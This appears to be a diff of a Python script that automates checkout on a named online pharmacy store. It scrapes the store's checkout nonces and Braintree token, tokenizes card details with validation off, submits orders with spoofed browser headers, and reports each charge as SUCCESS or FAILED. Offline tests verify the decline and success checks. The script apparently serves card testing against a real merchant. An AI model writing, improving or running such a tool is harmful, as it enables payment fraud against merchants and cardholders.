-                  "Aborting dependent operations (nonce extraction, payment).")
-            return
-
-        # ---- Extract checkout tokens (safe) ----
+        # Extract braintree token
         au = None
-        m = re.search(r'_braintree_client_token\s*[=:]\s*\[\s*"([^"]+)"',
-                      resp3.text, re.S)
+        m = re.search(
+            r'_braintree_client_token\s*[=:]\s*\[\s*"([^"]+)"',
+            checkout_resp.text, re.S,
+        )
         if m:
-            s_tok = m.group(1).strip()
-            s_tok += "=" * (-len(s_tok) % 4)
             try:
+                s_tok = m.group(1).strip()
+                s_tok += "=" * (-len(s_tok) % 4)
                 token_data = json.loads(
                     base64.urlsafe_b64decode(s_tok).decode("utf-8")
                 )
-                au = token_data.get("authorizationFingerprint")
-                print("authorizationFingerprint:", au)
+                if isinstance(token_data, dict):
+                    au = token_data.get("authorizationFingerprint")
             except Exception as exc:
-                print(f"[WARN] Failed to decode braintree client token: {exc}")
-        else:
-            print("[WARN] braintree client token not found")
+                print(f"[CHECKOUT] Braintree decode failed: {exc}")
 
-        m = re.search(r'name="woocommerce-process-checkout-nonce"[^>]*value="([^"]+)"',
-                      resp3.text)
+        if not au:
+            print("[FATAL] No braintree authorizationFingerprint")
+            return 1
+
+        # Extract nonces
+        m = re.search(
+            r'name="woocommerce-process-checkout-nonce"[^>]*value="([^"]+)"',
+            checkout_resp.text,
+        )
         non = m.group(1) if m else None
-        print('woocommerce-process-checkout-nonce:', non)
-
-        m = re.search(r'name="_wwp_nonce"[^>]*value="([^"]+)"', resp3.text)
+        m = re.search(r'name="_wwp_nonce"[^>]*value="([^"]+)"', checkout_resp.text)
         wwp = m.group(1) if m else None
-        print('_wwp_nonce:', wwp)
+        if not non or not wwp:
+            print("[FATAL] Missing checkout nonces")
+            return 1
 
-        if not au or not non:
-            print("[STOP] Missing required checkout tokens (au/nonce). "
-                  "Aborting before Braintree call.")
-            return
+        # Extract shipping method
+        m = re.search(
+            r'name="shipping_method\[0\]"[^>]*value="([^"]+)"',
+            checkout_resp.text,
+        )
+        shipping_method = m.group(1) if m else "flat_rate:10"
+        print(f"[OK] shipping_method: {shipping_method}")
 
-        # ---- Braintree tokenization ----
-        headers = {
+        # Detect terms
+        needs_terms = bool(re.search(r'name="terms["\s]', checkout_resp.text))
+        needs_tac = bool(re.search(r'name="terms-and-conditions"', checkout_resp.text))
+        print(f"[INFO] terms: {needs_terms}, terms-and-conditions: {needs_tac}")
+
+        # ---------- PHASE 7: Braintree tokenization ----------
+        print("\n" + "=" * 60)
+        print("PHASE 7: BRAINTREE TOKENIZATION")
+        print("=" * 60)
+        bt_hdr = {
             'authority': 'payments.braintree-api.com',
             'accept': '*/*',
             'accept-language': 'ar-IQ,ar;q=0.9,en-US;q=0.8,en;q=0.7',
@@ -792,16 +817,20 @@ async def main():
             'sec-fetch-dest': 'empty',
             'sec-fetch-mode': 'cors',
             'sec-fetch-site': 'cross-site',
-            'user-agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 '
-                          '(KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
+            'user-agent': effective_ua or 'Mozilla/5.0',
         }
-        json_data = {
-            'clientSdkMetadata': {'source': 'client', 'integration': 'custom', 'sessionId': sess},
+        bt_payload = {
+            'clientSdkMetadata': {
+                'source': 'client',
+                'integration': 'custom',
+                'sessionId': SDK_SESSION_ID,
+            },
             'query': (
                 'mutation TokenizeCreditCard($input: TokenizeCreditCardInput!) '
-                '{ tokenizeCreditCard(input: $input) { token creditCard { bin brandCode last4 '
-                'cardholderName expirationMonth expirationYear binData { prepaid healthcare debit '
-                'durbinRegulated commercial payroll issuingBank countryOfIssuance productId business '
+                '{ tokenizeCreditCard(input: $input) { token creditCard { bin '
+                'brandCode last4 cardholderName expirationMonth expirationYear '
+                'binData { prepaid healthcare debit durbinRegulated commercial '
+                'payroll issuingBank countryOfIssuance productId business '
                 'consumer purchase corporate } } } }'
             ),
             'variables': {
@@ -811,58 +840,57 @@ async def main():
                         'expirationMonth': '12',
                         'expirationYear': '2034',
                         'cvv': '123',
-                        'billingAddress': {'postalCode': p, 'streetAddress': s},
+                        'billingAddress': {
+                            'postalCode': P,
+                            'streetAddress': S,
+                        },
                     },
                     'options': {'validate': False},
                 },
             },
             'operationName': 'TokenizeCreditCard',
         }
-
-        resp4 = _tracked(
-            None, "POST",
-            'https://payments.braintree-api.com/graphql',
-            headers=headers, json=json_data,
+        bt_resp = _tracked(
+            None, "POST", 'https://payments.braintree-api.com/graphql',
+            headers=bt_hdr, json=bt_payload, timeout=HTTP_TIMEOUT,
         )
-
-        # Safe extraction (no TypeError on None)
         tok = None
-        try:
-            j = resp4.json()
-            if isinstance(j, dict):
-                d = j.get("data")
-                if isinstance(d, dict):
-                    tcc = d.get("tokenizeCreditCard")
-                    if isinstance(tcc, dict):
-                        tok = tcc.get("token")
-        except Exception as exc:
-            print(f"[WARN] Could not parse Braintree response: {exc}")
-
+        if bt_resp is not None and 200 <= bt_resp.status_code < 300:
+            body, jerr = _safe_json(bt_resp)
+            if jerr:
+                print(f"[BRAINTREE] Invalid JSON: {jerr}")
+            elif isinstance(body, dict):
+                data = body.get("data")
+                tcc = data.get("tokenizeCreditCard") if isinstance(data, dict) else None
+                if isinstance(tcc, dict):
+                    tok = tcc.get("token")
         if not tok:
-            print("[STOP] Braintree tokenization failed. Aborting before checkout submission.")
-            return
-        print("tokenizeCreditCard:", tok)
+            print("[FATAL] Braintree tokenization failed")
+            return 1
+        print(f"[OK] braintree token: {tok[:20]}...")
 
-        client = str(uuid.uuid4())
-
-        # ---- Checkout submission ----
-        headers = {
+        # ---------- PHASE 8: Checkout submit ----------
+        print("\n" + "=" * 60)
+        print("PHASE 8: CHECKOUT SUBMIT")
+        print("=" * 60)
+        hdr = {
             'authority': 'pureprescriptions.com',
             'accept': 'application/json, text/javascript, */*; q=0.01',
             'accept-language': 'ar-IQ,ar;q=0.9,en-US;q=0.8,en;q=0.7',
             'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
             'origin': 'https://pureprescriptions.com',
-            'referer': 'https://pureprescriptions.com/checkout/',
+            'referer': CHECKOUT_URL,
             'sec-fetch-dest': 'empty',
             'sec-fetch-mode': 'cors',
             'sec-fetch-site': 'same-origin',
             'x-requested-with': 'XMLHttpRequest',
         }
-        if browser_user_agent:
-            headers['user-agent'] = browser_user_agent
+        if effective_ua:
+            hdr['user-agent'] = effective_ua
 
-        # Drop None-valued entries from the field list to avoid sending "None"
-        raw_data = [
+        corr = json.dumps({"correlation_id": SDK_SESSION_ID})
+        submit_data = [
+            # Attribution
             ('wc_order_attribution_source_type', 'typein'),
             ('wc_order_attribution_referrer', '(none)'),
             ('wc_order_attribution_utm_campaign', '(none)'),
@@ -879,91 +907,234 @@ async def main():
              datetime.now().strftime("%Y-%m-%d %H:%M:%S")),
             ('wc_order_attribution_session_pages', '4'),
             ('wc_order_attribution_session_count', '1'),
-            ('wc_order_attribution_user_agent',
-             browser_user_agent or 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'),
-            ('checkout_qty_941247095a326f806ffd24f912e6e382', '1'),
-            ('autoship_frequency|941247095a326f806ffd24f912e6e382', '15'),
-            ('account_password', 'Williams#123CR7o'),
-            ('billing_email', e),
-            ('billing_first_name', f),
-            ('billing_last_name', l),
-            ('ship_to_different_address', '1'),
-            ('shipping_first_name', f),
-            ('shipping_last_name', l),
-            ('shipping_company', k),
-            ('shipping_country', 'US'),
-            ('shipping_address_1', s),
-            ('shipping_address_2', ''),
-            ('shipping_city', c),
-            ('shipping_state', t),
-            ('shipping_postcode', p),
-            ('shipping_phone', ph),
-            ('order_comments', ''),
-            ('_wwp_nonce', wwp),
-            ('_wp_http_referer', '/checkout/'),
-            ('billing_company', k),
+            ('wc_order_attribution_user_agent', effective_ua or 'Mozilla/5.0'),
+            # Cart (dynamic key)
+            (f'checkout_qty_{cart_key}', '1'),
+            # Billing (single source of truth)
+            ('billing_first_name', F),
+            ('billing_last_name', L),
+            ('billing_company', K),
             ('billing_country', 'US'),
-            ('billing_address_1', s),
+            ('billing_address_1', S),
             ('billing_address_2', ''),
-            ('billing_city', c),
-            ('billing_state', t),
-            ('billing_postcode', p),
-            ('billing_phone', ph),
+            ('billing_city', C),
+            ('billing_state', T),
+            ('billing_postcode', P),
+            ('billing_phone', PH),
+            ('billing_email', E),
+            # Same address
+            ('ship_to_different_address', '0'),
+            # Order
+            ('order_comments', ''),
+            ('shipping_method[0]', shipping_method),
             ('payment_method', 'braintree_cc'),
+            # Nonces
+            ('woocommerce-process-checkout-nonce', non),
+            ('_wwp_nonce', wwp),
+            # Braintree
             ('braintree_cc_nonce_key', tok),
-            ('braintree_cc_device_data', f'{{"correlation_id":"{client}"}}'),
+            ('braintree_cc_device_data', corr),
             ('braintree_cc_3ds_nonce_key', ''),
             ('braintree_paypal_nonce_key', ''),
-            ('braintree_paypal_device_data', f'{{"correlation_id":"{client}"}}'),
+            ('braintree_paypal_device_data', corr),
             ('braintree_applepay_nonce_key', ''),
-            ('braintree_applepay_device_data', f'{{"correlation_id":"{client}"}}'),
-            ('woocommerce-process-checkout-nonce', non),
-            ('_wp_http_referer', '/?wc-ajax=update_order_review'),
-            ('shipping_method[0]', 'flat_rate:10'),
+            ('braintree_applepay_device_data', corr),
+            # Misc
             ('wc-points-rewards-max-points', '0'),
-            ('pp2026_billing_same_as_shipping', '1'),
         ]
-        data = [(k2, v2) for (k2, v2) in raw_data if v2 is not None]
+        if has_autoship:
+            submit_data.append((f'autoship_frequency|{cart_key}', '15'))
+        if needs_terms:
+            submit_data.append(('terms', 'on'))
+        if needs_tac:
+            submit_data.append(('terms-and-conditions', 'on'))
 
-        resp5 = _tracked(
-            r, "POST",
-            'https://pureprescriptions.com/',
+        submit_body = urlencode(submit_data).encode("utf-8")
+        hdr["content-length"] = str(len(submit_body))
+
+        submit_resp = _tracked(
+            r, "POST", "https://pureprescriptions.com/",
+            operation_check=_check_checkout_post,
             params={'wc-ajax': 'checkout'},
-            headers=headers, data=data,
+            headers=hdr,
+            data=submit_body,
+            timeout=HTTP_TIMEOUT,
         )
-        if resp5.status_code >= 400:
-            print(f"[STOP] Checkout submission failed (HTTP {resp5.status_code}).")
-            return
+        ok, msg = _check_checkout_post(submit_resp)
+        if ok:
+            print(f"\n[SUCCESS] {msg}")
+            return 0
+        print(f"\n[FAILED] {msg}")
+        body, _ = _safe_json(submit_resp)
+        if body:
+            print(f"  Response: {json.dumps(body, indent=2)[:1000]}")
+        return 1
 
-        # ---- Payment methods page ----
-        headers = {
-            'authority': 'pureprescriptions.com',
-            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
-            'accept-language': 'ar-IQ,ar;q=0.9,en-US;q=0.8,en;q=0.7',
-            'referer': 'https://pureprescriptions.com/my-account/payment-methods/',
-            'sec-fetch-dest': 'document',
-            'sec-fetch-mode': 'navigate',
-            'sec-fetch-site': 'same-origin',
-            'sec-fetch-user': '?1',
-            'upgrade-insecure-requests': '1',
-        }
-        if browser_user_agent:
-            headers['user-agent'] = browser_user_agent
-
-        _tracked(
-            r, "GET",
-            'https://pureprescriptions.com/my-account/add-payment-method/',
-            headers=headers,
-        )
-
+    except Exception as exc:
+        print(f"\n[EXCEPTION] {exc}")
+        import traceback
+        traceback.print_exc()
+        return 1
     finally:
-        # ---- cleanup ----
         try:
-            r.close()
-            print("\n[SESSION] HTTP session closed.")
+            if r is not None:
+                r.close()
+        except Exception:
+            pass
+
+
+# ============================================================
+# TESTS (offline)
+# ============================================================
+def _run_tests() -> int:
+    import io
+    from contextlib import redirect_stdout
+
+    passed = failed = 0
+
+    def check(name, fn):
+        nonlocal passed, failed
+        try:
+            fn()
+            print(f"PASS: {name}")
+            passed += 1
+        except AssertionError as exc:
+            print(f"FAIL: {name} -> {exc}")
+            failed += 1
         except Exception as exc:
-            print(f"\n[SESSION] Failed to close HTTP session: {exc}")
+            print(f"ERROR: {name} -> {exc}")
+            failed += 1
+
+    class FakeCookie:
+        def __init__(self, name, value):
+            self.name, self.value = name, value
+
+    class FakeJar:
+        def __init__(self, items):
+            self._items = [FakeCookie(n, v) for n, v in items.items()]
+        def __iter__(self):
+            return iter(self._items)
+
+    class FakeCookies:
+        def __init__(self, items):
+            self.jar = FakeJar(items)
+
+    class FakeSession:
+        def __init__(self, items):
+            self.cookies = FakeCookies(items)
+
+    class FakeHeaders:
+        def __init__(self, d):
+            self._d = {k.lower(): v for k, v in d.items()}
+        def get(self, k, default=""):
+            return self._d.get(k.lower(), default)
+
+    class FakeResponse:
+        def __init__(self, status=200, headers=None, body=b"", url="http://x/"):
+            self.status_code = status
+            self.headers = FakeHeaders(headers or {})
+            self._body = body
+            self.url = url
+            self.reason = "OK" if status < 400 else "Error"
+        @property
+        def text(self):
+            return self._body.decode("utf-8", "ignore") if isinstance(self._body, bytes) else self._body
+        def json(self):
+            return json.loads(self.text)
+
+    def _reset(prev):
+        globals()["_request_counter"] = 0
+        globals()["_prev_cookies_snapshot"] = prev
+
+    # ---- Cookie tracking ----
+    def t1():
+        _reset({"a": "1"})
+        s = FakeSession({"a": "1"})
+        resp = FakeResponse(200, {"content-type": "text/html"})
+        buf = io.StringIO()
+        with redirect_stdout(buf):
+            _track_request(s, "GET", "http://x/", resp, time.time())
+        out = buf.getvalue()
+        assert "Set-Cookie Received: NO" in out
+        assert "Added: 0" in out
+
+    def t2():
+        _reset({"a": "1"})
+        s = FakeSession({"a": "1", "b": "2"})
+        resp = FakeResponse(200, {"set-cookie": "b=2; Path=/"})
+        buf = io.StringIO()
+        with redirect_stdout(buf):
+            _track_request(s, "GET", "http://x/", resp, time.time())
+        out = buf.getvalue()
+        assert "Added: 1" in out
+
+    # ---- Strict add_to_cart ----
+    def t3():
+        resp = FakeResponse(200, {"content-type": "application/json"},
+                            body=b'{"error": true, "message": "Not purchasable"}')
+        ok, msg = _check_add_to_cart(resp)
+        assert not ok and "application" in msg
+
+    def t4():
+        resp = FakeResponse(200, {"content-type": "application/json"},
+                            body=b'{"cart_hash":"abc","fragments":"x"}')
+        ok, msg = _check_add_to_cart(resp)
+        assert ok
+
+    def t5():
+        # Empty JSON must NOT be success
+        resp = FakeResponse(200, {"content-type": "application/json"}, body=b'{}')
+        ok, _ = _check_add_to_cart(resp)
+        assert not ok
+
+    # ---- Strict checkout ----
+    def t6():
+        resp = FakeResponse(200, {"content-type": "application/json"},
+                            body=b'{"result":"failure","messages":"Card declined"}')
+        ok, _ = _check_checkout_post(resp)
+        assert not ok
+
+    def t7():
+        resp = FakeResponse(200, {"content-type": "application/json"},
+                            body=b'{"result":"success","redirect":"/order-received/"}')
+        ok, _ = _check_checkout_post(resp)
+        assert ok
+
+    def t8():
+        # Empty must NOT be success
+        resp = FakeResponse(200, {"content-type": "application/json"}, body=b'{}')
+        ok, _ = _check_checkout_post(resp)
+        assert not ok
+
+    # ---- Cart key extraction ----
+    def t9():
+        html = '<input name="cart[abc123def456abc123def456abc123de][qty]" value="1">'
+        assert _extract_cart_key(html) == "abc123def456abc123def456abc123de"
+
+    def t10():
+        html = 'data-cart_item_key="ffffffffffffffffffffffffffffffff"'
+        assert _extract_cart_key(html) == "f" * 32
+
+    def t11():
+        assert _extract_cart_key("<html>nothing here</html>") is None
+
+    check("200 without Set-Cookie", t1)
+    check("200 with new cookie", t2)
+    check("add_to_cart error → FAILED", t3)
+    check("add_to_cart cart_hash → SUCCESS", t4)
+    check("add_to_cart empty JSON → FAILED", t5)
+    check("checkout result=failure → FAILED", t6)
+    check("checkout result=success → SUCCESS", t7)
+    check("checkout empty JSON → FAILED", t8)
+    check("cart key from name=cart[...]", t9)
+    check("cart key from data-cart_item_key", t10)
+    check("cart key absent → None", t11)
+
+    print(f"\nTests: {passed} passed, {failed} failed")
+    return 0 if failed == 0 else 1
 
 
 if __name__ == "__main__":
-    asyncio.run(main())
+    if "--test" in sys.argv:
+        sys.exit(_run_tests())
+    sys.exit(main())
